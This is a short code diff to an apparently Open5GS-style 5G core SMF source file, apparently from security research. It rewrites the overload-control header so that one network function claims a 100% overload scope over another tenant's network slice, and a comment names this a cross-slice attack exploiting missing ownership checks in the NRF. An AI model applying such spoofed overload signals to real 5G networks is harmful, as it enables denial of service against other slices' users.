@@ -1301,10 +1301,15 @@ void smf_sbi_send_overload_rejection(ogs_sbi_stream_t *stream)
     //          "Overload-Reduction-Metric: 80%%; NF-Instance: %s",
     //          time_buf, smf_nf_instance_id_str);
 
-        // CORRECTED snprintf with escaped double quotes (\"...\") and PascalCase
+    /* CROSS-SLICE ATTACK per 3GPP TS 29.500 §5.2.3.2.9 (Example 3 pattern):
+     * SMF-B (legitimately owns Slice 2, sd=000002) sends OCI with S-NSSAI scope
+     * pointing to Slice 1 (sd=000001). NRF accepted this NF-Set claim without
+     * verifying semantic ownership — that is the gap we demonstrate.
+     * Format: semicolon-delimited, "Param: value" per ABNF in TS 29.500. */
     snprintf(oci_header_value, sizeof(oci_header_value),
-             "Timestamp=\"%s\", Period-of-Validity=60, "
-             "Overload-Reduction-Metric=80, NF-Instance=\"%s\"",
+             "Timestamp: %s; Period-of-Validity: 300s; "
+             "Overload-Reduction-Metric: 100%%; NF-Instance: %s; "
+             "S-NSSAI: {\"sst\": 1, \"sd\": \"000001\"}; DNN: internet",
              time_buf, smf_nf_instance_id_str);
     
     ogs_sbi_header_set(response->http.headers, "3gpp-sbi-oci", oci_header_value);
